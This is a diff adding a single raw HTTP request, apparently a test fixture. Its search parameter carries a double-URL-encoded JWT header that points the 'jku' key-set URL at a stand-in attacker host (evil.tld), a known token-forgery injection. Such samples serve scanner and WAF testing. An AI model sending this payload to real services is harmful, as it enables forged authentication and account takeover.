@@ -1,0 +1,4 @@
+GET /a?search=%257B%2522jku%2522%253A%2522https%253A%252F%252Fevil.tld%252Fjwks.json%2522%252C%2522alg%2522%253A%2522RS256%2522%257D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
